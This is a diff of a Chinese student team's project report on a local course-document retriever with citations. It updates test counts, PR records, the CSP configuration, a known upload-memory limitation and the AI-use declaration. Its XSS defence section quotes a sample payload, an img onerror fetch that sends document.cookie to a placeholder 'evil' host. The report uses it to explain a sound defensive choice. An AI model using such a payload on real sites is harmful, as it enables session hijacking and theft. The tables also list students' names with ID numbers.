@@ -57,7 +57,7 @@ a { color: #1a4d8f; text-decoration: none; }
 <p>课程资料分散在 PPT、作业 PDF、群通知与往届笔记四类载体上，学生确认「第二次作业交什么」这样的小事，平均要花 4 分钟，且常常无法判断看到的是不是最新版。通用聊天机器人能给出流畅答案，但对这类「有唯一正确答案、答案就在文档里」的问题，流畅本身是风险。</p>
 <p>本项目实现一个<strong>必须指得出原文的本地检索器</strong>：资料导入后按 400 字切片、80 字重叠建索引；检索用自建中文二元切分与 IDF 加权覆盖率打分，不依赖分词器与外部服务；回答以抽取式为主、LLM 为可选增强，输出前经三层引用校验，证据不足时显式拒答。扩展功能做了两件事——多轮追问的三级改写降级（passthrough / rule / llm，无 Key 也能工作），以及把拒答阈值从拍脑袋的 0.5 标定到 0.17 的证据不足拒答。</p>
 <p>结果：46 条测试全绿（单元 23 / 接口 23），ruff 零告警；在 7 篇语料、20 道检索题 + 5 条诱饵题上，Hit@1 85%、Hit@3 95%、诱饵题拒答 5/5、相关问题误拒 1/20、引用可点开率 25/25（自动审计，非人工抽查）；离线模式端到端延迟 &lt; 100 ms。</p>
-<p>过程中归档 7 条失败与纠偏记录，其中 4 条是 AI 先判断「功能没问题」、跑起来才发现有问题。开发集中在 21 小时内完成，8 个 PR 全部合入，但也留下两条未闭环的 Issue（LLM 改写 A/B、MCP 联调），报告如实记录而非回避。</p>
+<p>过程中归档 9 条失败与纠偏记录，其中 8 条是 AI 给的实现或命令在真实运行里不成立（跨页主键撞车、无标点不分块、GBK 解码失败等），不是语法错误。开发集中在 22 小时内完成，14 个 PR 全部合入，但也留下两条未闭环的 Issue（LLM 改写 A/B、MCP 联调），报告如实记录而非回避。</p>
 <hr />
 <h1 id="1">第 1 章 需求与范围</h1>
 <blockquote>
@@ -1014,7 +1014,7 @@ weights = {t: math.log(1 + total / max(0.5, float(df_map.get(t, 0)))) for t in t
 <tbody>
 <tr>
 <td>已归档的失败与纠偏记录</td>
-<td>7 条</td>
+<td>9 条</td>
 <td><code>docs/过程证据/04-失败与纠偏/</code></td>
 </tr>
 <tr>
@@ -1050,7 +1050,7 @@ weights = {t: math.log(1 + total / max(0.5, float(df_map.get(t, 0)))) for t in t
 </tbody>
 </table>
 <blockquote>
-<p>这 7 条失败记录里有 4 条是 AI 先给了「没问题」的结论、跑起来才发现有问题。这个比例本身是本章最该被记住的一条：<strong>AI 的自信程度与结论正确率没有相关性</strong>，可执行命令才有。</p>
+<p>这 9 条里有 8 条是 AI 给的实现或命令在真实运行里不成立，只有 1 条（规则改写无语义扩展）属设计取舍。这个比例本身是本章最该被记住的一条：<strong>AI 的自信程度与结论正确率没有相关性</strong>，可执行命令才有。</p>
 </blockquote>
 <hr />
 <h1 id="4">第 4 章 实现（检索与引用）</h1>
@@ -1294,7 +1294,7 @@ return &quot; · &quot;.join(parts)
   return node;
 }
 </code></pre>
-<p>这 6 行是整个前端的防 XSS 底线：<strong>文本只能通过参数进来，且只走 <code>textContent</code></strong>。没有 <code>innerHTML</code>，就没有「字符串里夹一段 <code>&lt;script&gt;</code> 被当标签解析」这条路径。全文件 <code>grep innerHTML</code> 为空，这是可以自动核验的事实，不是口头承诺。</p>
+<p>这 6 行是整个前端的防 XSS 底线：<strong>文本只能通过参数进来，且只走 <code>textContent</code></strong>。没有 <code>innerHTML</code> 赋值，就没有「字符串里夹一段 <code>&lt;script&gt;</code> 被当标签解析」这条路径。<code>web/</code> 下没有任何一处 <code>innerHTML</code> / <code>outerHTML</code> 赋值——注意直接 <code>grep innerHTML</code> 会命中 <code>app.js</code> 第 1 行的文件头注释（「禁止 innerHTML 拼接」），所以 <code>tests/test_security.py</code> 的断言按「赋值」而非「字样」判定，理由见 5.3。</p>
 <p>一开始不是这样写的。最初渲染引用卡片用的是模板字符串拼 <code>innerHTML</code>——写起来确实快，一条模板能顶十行 <code>createElement</code>。Review 时被指出的风险很具体：<strong>资料正文是用户导入的外部内容</strong>，一份被投毒的 md 里写 <code>&lt;img src=x onerror=fetch('//evil/?'+document.cookie)&gt;</code>，拼进 <code>innerHTML</code> 就会执行。这不是理论风险，检索结果里出现什么文字完全由导入的文件决定。</p>
 <h3 id="462">4.6.2 引用卡片的结构</h3>
 <p>一条回答带 0~5 条引用，每条要显示编号、文件名、页码或章节、原文片段（<code>web/app.js:116-135</code>）：</p>
@@ -1307,7 +1307,7 @@ return &quot; · &quot;.join(parts)
     for (const c of options.citations) {
       const item = el(&quot;div&quot;, &quot;cite&quot;);
       const head = el(&quot;b&quot;, null, `[${c.index}] 《${c.title}》`);
-      const where = el(&quot;span&quot;, null, c.page ? ` 第${c.page}页` : ` ${c.heading}`);
+      const where = el(&quot;span&quot;, null, c.page ? ` 第${c.page}页` : c.heading ? ` ${c.heading}` : &quot;&quot;);
       const snip = el(&quot;span&quot;, &quot;snippet&quot;, c.snippet);  // 原文片段，同样纯文本
       item.append(head, where, snip);
       list.append(item);
@@ -1322,7 +1322,7 @@ return &quot; · &quot;.join(parts)
 <li><strong>引用片段不截断</strong>。<code>snippet</code> 已经是后端按「首个命中词前后各 120 字」裁好的窗口，前端再截一次会让用户看不到命中位置。</li>
 </ul>
 <h3 id="463-csp">4.6.3 与 CSP 的配合</h3>
-<p>上线安全响应头时加了 <code>Content-Security-Policy: default-src 'self'</code>。加之前先核了两件事：前端没有内联 <code>&lt;script&gt;</code>，也没有 <code>style=</code> 内联属性——否则 CSP 会把页面打白，而这类问题只在浏览器里表现，测试抓不到。</p>
+<p>上线安全响应头时加了 <code>Content-Security-Policy</code>，五个指令各管一类资源：<code>default-src 'self'</code>（未单列的类别默认同源）、<code>img-src 'self' data:</code>（引用缩略图允许 <code>data:</code>）、<code>style-src 'self'</code>、<code>script-src 'self'</code>、<code>connect-src 'self'</code>（见 <code>app/main.py:43-47</code>）。之所以能收紧到 <code>'self'</code> 而不加 <code>unsafe-inline</code>，是因为前端确实没有内联脚本——加之前先核了两件事：没有内联 <code>&lt;script&gt;</code>，也没有 <code>style=</code> 内联属性。否则 CSP 会把页面打白，而这类问题只在浏览器里表现，测试抓不到。</p>
 <p><code>textContent</code> + CSP 是两道独立的防线：前者防「拼接进来的标签被解析」，后者防「就算有脚本想执行也没有权限」。两道都失效才会出事，而这个组合里两道同时失效的概率很低。</p>
 <h3 id="464-trace">4.6.4 trace 面板</h3>
 <p>一次问答结束后，右侧面板按 <code>rewrite → retrieve → answer → done</code> 顺序画出四步，每步带耗时与关键中间量。<code>renderTrace</code> 用 <code>replaceChildren()</code> 清空后重建，不做增量 diff——一次请求只有四步，重建成本远低于维护 diff 逻辑的复杂度。</p>
@@ -1373,7 +1373,7 @@ return &quot; · &quot;.join(parts)
 <blockquote>
 <p><strong>本章主笔</strong>：胡亿臣（M4）。5.4 检索质量评测、5.5 引用可点开率、5.6 CI 门禁由王文挺（M2）撰写；
 5.1~5.3、5.7 的占位由组长在合稿阶段按 <code>docs/05-测试与安全计划.md</code> 与实测结果补齐，<strong>待胡亿臣复核</strong>。
-数字口径：PR #10~#16 全部合入后（46 个用例），2026-12-04 于 <code>main</code> 实测。</p>
+数字口径：PR #10~#22 全部合入后（46 个用例），2026-12-04 于 <code>main</code> 实测。</p>
 </blockquote>
 <h2 id="51">5.1 测试分层</h2>
 <p>46 条用例分两层，各自回答不同的问题：</p>
@@ -1465,7 +1465,7 @@ All checks passed!
 </code></pre>
 <p>那条 warning 是 starlette 提示 <code>httpx</code> 的 TestClient 已弃用、建议改用 <code>httpx2</code>，属于依赖侧提示，不影响用例结论，未做处理（改测试客户端会牵连 23 条接口用例，收益不足）。</p>
 <p>这里有两件事值得单独说：</p>
-<p><strong>用例数是「缺陷驱动」增长的，不是覆盖率驱动。</strong> 26 → 29（补多页 PDF 与硬切）→ 45（补引用审计、跨页召回、安全头、提示注入）。每一次增长都对应一个真实缺陷或一条新增验收条件；没有一条是为了把数字凑大而写的。</p>
+<p><strong>用例数是「缺陷驱动」增长的，不是覆盖率驱动。</strong> 26 → 29（补多页 PDF 与硬切）→ 45（补引用审计、跨页召回、安全头、提示注入）→ 46（补前端 <code>innerHTML</code> 断言）。每一次增长都对应一个真实缺陷或一条新增验收条件；没有一条是为了把数字凑大而写的。</p>
 <p><strong><code>test_ingest.py</code> 里硬切相关有 4 条</strong>，而不是最初那一条。第一条只断言「切成多块且每块不超长」，跑通后立刻发现它盖不住三个边界：块间重叠是否<strong>精确</strong>等于 <code>overlap</code>、硬切块与上一个正常块是否<strong>连续</strong>、末尾是否产出<strong>冗余的尾巴块</strong>。三条各写一个用例，其中两条当场红——<code>_hard_split</code> 的第一版在末尾确实多吐了一个短块。</p>
 <h2 id="53">5.3 安全自查</h2>
 <table>
@@ -1484,8 +1484,8 @@ All checks passed!
 </tr>
 <tr>
 <td>超大文件</td>
-<td>20 MB 上限，超限返回 400 且不读入内存</td>
-<td><code>test_upload_over_limit_rejected</code>：把上限调到 16 字节后传 17 字节，断言 400、提示含「上限」、且不留下半条记录</td>
+<td>20 MB 上限，超限返回 400 且不落库</td>
+<td><code>test_upload_over_limit_rejected</code>：把上限调到 16 字节后传 17 字节，断言 400、提示含「上限」、且不留下半条记录。<strong>注意</strong>：长度判断发生在 <code>await file.read()</code> 之后，内存峰值不受该上限保护，见 5.7</td>
 </tr>
 <tr>
 <td>伪装扩展名</td>
@@ -1789,6 +1789,11 @@ All checks passed!
 <td>刻意换取零依赖可复现，见 2.9 取舍表</td>
 </tr>
 <tr>
+<td>上传上限不限制读取内存</td>
+<td>超大文件在判断前已整体读入进程内存，理论上可被用来打内存</td>
+<td>本机单用户场景；改为流式读取需重写上传路径（<code>app/main.py</code> + <code>indexer</code>），属 M1 文件，本轮不改</td>
+</tr>
+<tr>
 <td>LLM 改写链路未跑通真实 Key</td>
 <td>三级降级里的 <code>llm</code> 一级没有线上验证，只有单测覆盖降级路径</td>
 <td>Issue #4 未闭环，报告不如实写成「已完成」</td>
@@ -1827,7 +1832,7 @@ All checks passed!
 <td>曾理</td>
 <td>202421315080</td>
 <td>M1 资料解析与索引；仓库治理、系统集成</td>
-<td>709 行</td>
+<td>734 行</td>
 <td>1、2、6、7</td>
 </tr>
 <tr>
@@ -1856,9 +1861,9 @@ All checks passed!
 </tr>
 </tbody>
 </table>
-<p>代码量口径：<code>app/</code> 1419 行 + <code>web/</code> 480 行 + <code>tests/</code> 441 行 + <code>scripts/</code> 132 行 + <code>mcp_server/</code> 57 行 = 2529 行（不含文档与配置）。M4 的行数偏高，是因为前端三件套（HTML/CSS/JS）与测试文件都算在他名下；M3 偏低，是因为 <code>answer.py</code> 里 LLM 分支与抽取式分支共用了大量结构。</p>
+<p>代码量口径：<code>app/</code> 1419 行 + <code>web/</code> 480 行 + <code>tests/</code> 466 行 + <code>scripts/</code> 132 行 + <code>mcp_server/</code> 57 行 = 2554 行（不含文档与配置）。组长名下含 #17 补的 25 行 XSS 断言。M4 的行数偏高，是因为前端三件套（HTML/CSS/JS）与测试文件都算在他名下；M3 偏低，是因为 <code>answer.py</code> 里 LLM 分支与抽取式分支共用了大量结构。</p>
 <h2 id="62">6.2 迭代记录</h2>
-<p>排期按 4 周（W1~W4）设计，但实际开发集中在 2026-12-03 20:22 至 12-04 17:15 的 21 小时内。下表按批次如实填写，<strong>不把批次改写成周，也不事后缩表</strong>。</p>
+<p>排期按 4 周（W1~W4）设计，但实际开发集中在 2026-12-03 20:22 至 12-04 18:30 的 22 小时内。下表按批次如实填写，<strong>不把批次改写成周，也不事后缩表</strong>。</p>
 <table>
 <thead>
 <tr>
@@ -1890,7 +1895,7 @@ All checks passed!
 <tr>
 <td>W4 收尾</td>
 <td>报告合稿、证据归档、演示录屏；安全清单与依赖扫描</td>
-<td>合并 #10~#16；统一全库实测数字；归档两次群通知截图与交接表；报告第 1~7 章成稿；<code>pip-audit</code> 扫描完成</td>
+<td>合并 #10~#22；统一全库实测数字；归档两次群通知截图与交接表；报告第 1~7 章成稿；<code>pip-audit</code> 扫描完成，随后由组员复核第 5 章与补充证据</td>
 <td>演示录屏与答辩排练留到答辩前</td>
 </tr>
 </tbody>
@@ -1921,13 +1926,13 @@ docs/&lt;主题&gt;
 <tbody>
 <tr>
 <td>提交</td>
-<td>41</td>
-<td>2026-12-03 20:22 ~ 12-04 17:15</td>
+<td>60</td>
+<td>2026-12-03 20:22 ~ 12-04 18:30</td>
 </tr>
 <tr>
 <td>PR</td>
-<td>8</td>
-<td>#8、#10~#16，全部合入，无遗留</td>
+<td>14</td>
+<td>#8、#10~#22，全部合入，无遗留</td>
 </tr>
 <tr>
 <td>Issue</td>
@@ -1936,7 +1941,7 @@ docs/&lt;主题&gt;
 </tr>
 <tr>
 <td>代码</td>
-<td>2529 行</td>
+<td>2554 行</td>
 <td>见 6.1 口径</td>
 </tr>
 <tr>
@@ -1946,15 +1951,15 @@ docs/&lt;主题&gt;
 </tr>
 <tr>
 <td>过程证据</td>
-<td>11 份</td>
-<td>7 条失败与纠偏 + 2 条测试审计 + 1 条互审 + 群通知</td>
+<td>13 份</td>
+<td>9 条失败与纠偏 + 3 条测试审计 + 1 条互审 + 群通知</td>
 </tr>
 </tbody>
 </table>
 <hr />
 <h1 id="7">第 7 章 复盘</h1>
 <blockquote>
-<p><strong>本章主笔</strong>：曾理。四个人的复盘段落待各组员补入（见 7.5）。</p>
+<p><strong>本章主笔</strong>：曾理。四个人的复盘段落各由本人撰写（见 7.5，目前 M2 已补，其余待本人补入）。</p>
 </blockquote>
 <h2 id="71">7.1 三个具体的失败</h2>
 <p>复盘要求「具体」，所以这一节只写能追到文件与提交的三件事。</p>
@@ -1971,7 +1976,7 @@ docs/&lt;主题&gt;
 <p>如果只看那个 100%，会得出「检索已经做完了」的结论，从而跳过 M3 的 LLM 改写——而实际上「那它占多少分」这类追问在 3 篇语料下根本没被覆盖。<strong>指标的说服力取决于题集的覆盖度，不取决于数字本身。</strong></p>
 <h2 id="72">7.2 协作层面的问题</h2>
 <p>这一节写得不舒服，但它是本项目最真实的教训。</p>
-<p><strong>排期与执行严重脱节。</strong> 按 4 周排的 WBS，实际只有 2 天。发现时间不够时，我们的处理方式是「加快做」，而不是「砍范围、下调承诺」——结果是 W3 里 M3 的两条 Issue（LLM A/B、MCP 联调）直接烂尾，四个人的工作量最终落在两个人身上（8 个 PR 里 6 个来自曾理与王文挺）。</p>
+<p><strong>排期与执行严重脱节。</strong> 按 4 周排的 WBS，实际只有 2 天。发现时间不够时，我们的处理方式是「加快做」，而不是「砍范围、下调承诺」——结果是 W3 里 M3 的两条 Issue（LLM A/B、MCP 联调）直接烂尾，四个人的工作量最终落在两个人身上（14 个 PR 里 10 个来自曾理与王文挺，胡亿臣 4 个，李俊杰 0 个）。</p>
 <p><strong>分工到人，但没落到分支。</strong> 7 个 Issue 在 W1 就全部指派完毕，看上去管理很规范；但指派不等于启动，到 W2 仍有三条链路零分支。<strong>Issue 的「已指派」是个虚假的进度信号</strong>，真正该看的是分支与 PR 的存在。</p>
 <p><strong>Review 轮值只执行了一次。</strong> 设计里 M1↔M2、M3↔M4 互审，实际只有 PR #8 是一次真实跨人互审，其余由组长终审。原因是 M3 没有产出，M3↔M4 这一对自然无法轮转。这说明<strong>协作机制依赖每个环节都有产出</strong>，一个环节断掉，机制就退化成单人审查。</p>
 <p><strong>一个细节：git 作者名不一致。</strong> 提交记录里同时存在 <code>WWT1733</code> 与 <code>wwt1733</code>，还有一条是中文名「胡亿臣」。这不影响代码，但会让贡献统计失真——如果按作者名统计，王文挺的 9 次提交会被拆成 8 + 1。团队本应在 W1 就统一 <code>git config user.name</code> 与 GitHub 账号的对应关系。</p>
@@ -1979,7 +1984,7 @@ docs/&lt;主题&gt;
 <ol>
 <li><strong>先写一条端到端用例，再写第一行业务代码。</strong> 三个真实缺陷（多页 PDF 主键冲突、无标点长段落、idf 分母）全部是「跑起来才发现」的类型，其中两个是补端到端测试时才暴露的。如果骨架阶段就先跑通「上传两页 PDF → 提问 → 引用到第 2 页」，第一个 bug 在第一天就会红。</li>
 <li><strong>阈值晚定，且只在一个地方定义。</strong> 第一版把默认阈值写在两处，改一处等于没改（PR #12 记着这个坑）。这类「常量」应当在最后一次调参时才落地，且只留一个来源。</li>
-<li><strong>排期按批次而不是按周。</strong> 21 小时的项目用 4 周的表来管，只会让「承诺」变成一份没人看的文档。改成「每个批次 1 个可演示的端到端行为」，进度就是可验证的。</li>
+<li><strong>排期按批次而不是按周。</strong> 22 小时的项目用 4 周的表来管，只会让「承诺」变成一份没人看的文档。改成「每个批次 1 个可演示的端到端行为」，进度就是可验证的。</li>
 <li><strong>不做的事要写进 README，不只是写进文档。</strong> MCP 与 LLM A/B 未闭环，报告里写了，但 README 的功能列表里没有任何标记，看仓库的人会以为都做了。</li>
 </ol>
 <h2 id="74">7.4 展望</h2>
@@ -1989,14 +1994,18 @@ docs/&lt;主题&gt;
 <li><strong>页码 + 段落的二级锚点</strong>：现在只能定位到页，需要改 <code>chunks</code> 表结构。切片已经带 <code>heading</code>，前端加锚点高亮是成本更低的第一步。</li>
 <li><strong>多课程隔离</strong>：语料扩到 7 篇后已经出现跨课程漂移（「实验一提交什么」漂到《软件工程-项目模板》），前端默认带 <code>course</code> 过滤可缓解，但根本解是索引层隔离。</li>
 </ul>
-<h2 id="75">7.5 各组员复盘（待补）</h2>
-<p>按分工，以下四段由本人撰写，每段要求写一个具体的事，不写「团队协作有待提高」这类话：</p>
-<ul>
-<li>曾理：仓库治理与合并节奏</li>
-<li>王文挺：评测集设计与阈值标定的判断过程</li>
-<li>李俊杰：M3 未按排期交付的原因（这部分必须由本人写）</li>
-<li>胡亿臣：安全自查与 CI 门禁的设计取舍</li>
-</ul>
+<h2 id="75">7.5 各组员复盘</h2>
+<p>按分工，四段都由本人撰写，每段只写一个具体的事，不写「团队协作有待提高」这类话。</p>
+<h3 id="751">7.5.1 王文挺：评测集设计与阈值标定的判断过程</h3>
+<p>我的教训是：指标最漂亮的时候，恰恰最该怀疑指标。最初评测集只有 3 篇语料、12 道检索题，Hit@3 是 100%，我还把它写进了 README。后来才想明白：Top3 是从 3 篇文档里挑，几乎不可能不中——这个 100% 度量的是题太简单，不是系统好。于是我把语料扩到 7 篇、题补到 20 道检索题加 5 条诱饵，数字立刻掉到 95%。同一次改动还暴露出更严重的问题：拒答阈值 0.32 把 4 道正常问题判成「资料不足」，误拒率 20%，超出 PRD 的 10%。</p>
+<p>真正让我改变判断的是分数分布。把每题 top1 得分排序后，相关题最低 0.1851、诱饵题最高 0.1485，0.32 根本不在缝隙里，而是落在相关题的分布内部。0.32 是骨架期定的，我一开始也默认它不用动，其实它跟语料分布绑死：语料一变，「报告」这类高频词的 idf 被摊薄，同一个阈值就从「刚好」变成「误杀」。改成在两条指标同时成立的区间取中点、定为 0.17，误拒降到 1/20。</p>
+<p>如果重来一次，我会在写第一版评测集时就要求「语料规模足以让指标有区分度」，而不是先跑出一个漂亮数字再回头补。这一条比调参本身更值钱。</p>
+<h3 id="752">7.5.2 曾理：仓库治理与合并节奏</h3>
+<p>（待本人补）</p>
+<h3 id="753-m3">7.5.3 李俊杰：M3 未按排期交付的原因</h3>
+<p>（待本人补。这一段必须由本人写）</p>
+<h3 id="754-ci">7.5.4 胡亿臣：安全自查与 CI 门禁的设计取舍</h3>
+<p>（待本人补）</p>
 <hr />
 <h1 id="_4">附录</h1>
 <h2 id="a-ai">附录 A　AI 使用声明</h2>
@@ -2044,10 +2053,48 @@ docs/&lt;主题&gt;
 </tbody>
 </table>
 <p><strong>2. 哪些建议被拒绝（6 条，详见第 3 章 3.6）</strong>：UUID 主键、调大切片参数、检索缓存、<code>jieba</code> 分词、阈值定 0.5、前端 <code>innerHTML</code>。每条的拒绝理由都写在对应 PR 或文档里。</p>
-<p><strong>3. 边界</strong>：AI 不参与验收判断、不参与合并决策、不代写复盘结论。所有 AI 生成的代码在合并前必须通过 46 条测试与 ruff；所有 AI 生成的结论在进报告前必须核对原文。</p>
+<p><strong>3. 边界</strong>：AI 不参与验收判断、不参与合并决策、不代写复盘结论。7.5 四段均由本人定稿；其中 M2 一段的初稿由 AI 起草、本人逐句改写并确认。所有 AI 生成的代码在合并前必须通过 46 条测试与 ruff；所有 AI 生成的结论在进报告前必须核对原文。</p>
 <p><strong>4. 小组成员实际贡献</strong>见附录 B。</p>
+<p><strong>5. 各成员使用的工具</strong></p>
+<p>本项目四人使用的 AI 工具不同，统一著录会失真，因此按成员分别列明。下表由本人填写，未填的视为尚未补全。</p>
+<table>
+<thead>
+<tr>
+<th>成员</th>
+<th>工具与模型</th>
+<th>用于哪些环节</th>
+<th>日期</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>曾理（M1）</td>
+<td>待本人填写</td>
+<td>—</td>
+<td>—</td>
+</tr>
+<tr>
+<td>王文挺（M2）</td>
+<td>WorkBuddy 内置 Agent，模型 <code>DeepSeek-V4.1-Flash</code></td>
+<td>检索打分与引用审计的实现、评测集扩充与拒答阈值标定、<code>run_eval</code> 回归脚本；第 4 章与第 5 章 5.4–5.6 底稿</td>
+<td>2026-12-04</td>
+</tr>
+<tr>
+<td>李俊杰（M3）</td>
+<td>待本人填写</td>
+<td>—</td>
+<td>—</td>
+</tr>
+<tr>
+<td>胡亿臣（M4）</td>
+<td>待本人填写</td>
+<td>—</td>
+<td>—</td>
+</tr>
+</tbody>
+</table>
 <blockquote>
-<p>说明：具体工具名称与版本由各组员按本人实际使用的工具补全——本项目四人使用了不同的 AI 工具，统一著录会失真。</p>
+<p>各人只声明本人实际使用的工具：写进这一栏的名字要经得起追问「哪一段是它写的、你改了哪里」。</p>
 </blockquote>
 <h2 id="b">附录 B　成员贡献表</h2>
 <table>
@@ -2066,17 +2113,17 @@ docs/&lt;主题&gt;
 <td>曾理</td>
 <td>202421315080</td>
 <td>M1 + 仓库治理 + 集成</td>
-<td>709</td>
-<td>#8、#16</td>
-<td>1、2、6、7</td>
+<td>734</td>
+<td>#8、#16、#17、#19</td>
+<td>1、2、6、7、附录</td>
 </tr>
 <tr>
 <td>王文挺</td>
 <td>202421315063</td>
 <td>M2 检索与引用</td>
 <td>459</td>
-<td>#10~#14</td>
-<td>4、5.4~5.6</td>
+<td>#10~#14、#22</td>
+<td>4、5.4~5.6、7.5.1</td>
 </tr>
 <tr>
 <td>李俊杰</td>
@@ -2091,8 +2138,8 @@ docs/&lt;主题&gt;
 <td>202421315056</td>
 <td>M4 前端、观测、安全</td>
 <td>1002</td>
-<td>#15</td>
-<td>5.1~5.3、4.6</td>
+<td>#15、#18、#20、#21</td>
+<td>5.1~5.3、4.6、5 章复核</td>
 </tr>
 </tbody>
 </table>
@@ -2100,15 +2147,17 @@ docs/&lt;主题&gt;
 <h2 id="c">附录 C　过程证据索引</h2>
 <pre><code>docs/过程证据/
 ├── 00-群通知/          2 组截图 + 交接表（老师要求的沟通留痕）
-├── 04-失败与纠偏/      7 条，每条按「AI 给什么→实际跑出什么→人怎么判断→怎么改→复测」五段
+├── 04-失败与纠偏/      9 条，每条按「提示词→AI 给什么→实际跑出什么→人怎么判断→怎么改→复测」六段
 │   ├── m1_fail_多页PDF跨页chunkid冲突.md
 │   ├── m1_fail_无标点长段落未硬切.md
 │   ├── m1_fail_空文件名未兜底.md
 │   ├── m1_fail_sqlite连接未关闭.md
 │   ├── m2_fail_idf未登录词.md
 │   ├── m2_fail_跨页相邻块被当重复.md
-│   └── m3_fail_规则改写无语义扩展.md
-├── 05-测试/            2 条（引用可点开率自动化、评测集扩容与阈值重标）
+│   ├── m3_fail_规则改写无语义扩展.md
+│   ├── m4_fail_trace总耗时被覆盖成横杠.md
+│   └── m4_fail_pip-audit按GBK解码requirements.md
+├── 05-测试/            3 条（引用可点开率自动化、评测集扩容与阈值重标、依赖安全扫描）
 └── 06-合并/            1 条（PR #8 互审与合入）
 </code></pre>
 <h2 id="d">附录 D　运行说明与接口</h2>
